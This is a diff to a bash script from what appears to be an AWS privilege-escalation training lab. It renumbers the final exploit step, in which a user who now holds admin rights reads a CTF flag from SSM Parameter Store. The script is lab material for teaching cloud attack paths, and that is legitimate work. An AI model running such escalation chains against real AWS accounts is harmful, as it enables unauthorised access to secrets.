@@ -482,20 +482,18 @@ FINAL_IDENTITY=$(aws sts get-caller-identity --query 'Arn' --output text)
 echo "Current identity: $FINAL_IDENTITY"
 echo -e "${GREEN}[OK] Switched to starting user credentials${NC}\n"
 
-# [OBSERVATION] Step 15: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 15: Escalation is proven by capturing the CTF flag in the next step${NC}"
 use_readonly_creds
 export AWS_REGION=$AWS_REGION
 export AWS_DEFAULT_REGION="$AWS_REGION"
 echo ""
 
-# [EXPLOIT] Step 16: Capture the CTF flag
+# [EXPLOIT] Step 15: Capture the CTF flag
 # The starting user now has AdministratorAccess attached, which grants ssm:GetParameter
 # implicitly. Use those credentials to read the scenario flag from SSM Parameter Store.
 use_starting_creds
 export AWS_REGION=$AWS_REGION
 export AWS_DEFAULT_REGION="$AWS_REGION"
-echo -e "${YELLOW}Step 16: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 15: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/sts-001-to-ecs-002-to-admin-to-admin"
 show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
